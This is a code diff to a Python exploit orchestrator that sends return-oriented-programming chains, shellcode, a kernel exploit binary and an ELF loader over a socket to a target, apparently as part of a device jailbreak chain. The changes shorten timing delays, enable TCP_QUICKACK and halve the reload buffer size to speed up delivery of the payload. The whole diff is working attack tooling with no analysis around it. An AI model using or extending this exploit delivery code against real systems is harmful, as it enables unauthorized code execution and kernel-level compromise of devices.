@@ -14,6 +14,7 @@ Flow:
 import struct
 import time
 import os
+import socket
 import rop
 import hashlib
 from rop import (
@@ -59,6 +60,10 @@ def _recv_exact(conn, n, timeout=45):  # zh tune: 10s→45s for slow relapse sta
         if not chunk:
             break
         buf += chunk
+        try:
+            conn.setsockopt(socket.IPPROTO_TCP, socket.TCP_QUICKACK, 1)
+        except OSError:
+            pass
     return buf
 
 
@@ -129,7 +134,7 @@ class RelapseOrchestrator(RelapseStageMixin):
     def _other_dest(self):
         return self.CHAIN_A if self._next_dest == 'B' else self.CHAIN_B
 
-    RELOAD_SIZE = 0xC000
+    RELOAD_SIZE = 0x6000
 
     def _send_chain(self, chain_bytes):
         dest = self._cur_dest()
@@ -588,7 +593,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         # Send shellcode binary
         chain = self.stage_recv_into(sc_base, (len(post_esc_bin) + 0xF) & ~0xF)
         self._send_chain(chain)
-        time.sleep(0.05)
+        time.sleep(0.005)
         conn.sendall(post_esc_bin.ljust((len(post_esc_bin) + 0xF) & ~0xF, b'\x00'))
         _recv_exact(conn, 4)
 
@@ -603,7 +608,7 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         chain = self.stage_recv_into(kexp_staging, staging_total)
         self._send_chain(chain)
-        time.sleep(0.05)
+        time.sleep(0.005)
         staging_blob = kexp_bin.ljust(kexp_pages, b'\x00') + elfldr_bin.ljust(elfldr_pages, b'\x00')
         conn.sendall(staging_blob)
         _recv_exact(conn, 4)
@@ -690,7 +695,7 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         chain = self.stage_recv_into(ARGS_ADDR, (len(args) + 0xF) & ~0xF)
         self._send_chain(chain)
-        time.sleep(0.02)
+        time.sleep(0.002)
         conn.sendall(bytes(args).ljust((len(args) + 0xF) & ~0xF, b'\x00'))
         _recv_exact(conn, 4)
 
@@ -738,7 +743,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         chain = self.stage_recv_into(sc_base + POST_RETURN_REPAIR_OFFSET,
                                      repair_code_len)
         self._send_chain(chain)
-        time.sleep(0.02)
+        time.sleep(0.002)
         conn.sendall(repair_bin.ljust(repair_code_len, b'\x00'))
         _recv_exact(conn, 4)
 
@@ -750,7 +755,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         repair_args_len = (len(repair_args) + 0xF) & ~0xF
         chain = self.stage_recv_into(ARGS_ADDR, repair_args_len)
         self._send_chain(chain)
-        time.sleep(0.02)
+        time.sleep(0.002)
         conn.sendall(repair_args.ljust(repair_args_len, b'\x00'))
         _recv_exact(conn, 4)
 
@@ -934,7 +939,7 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     buf_off = rop.N_BUF_RECV
     BUF = N + buf_off
     CHAIN_B = N + buf_off + 0x41E90
-    RELOAD_SIZE = 0xC000
+    RELOAD_SIZE = 0x6000
     CONN_FD_LOC = BUF + 0x1000
 
     r = Rop(N, LC, LK_base, base)
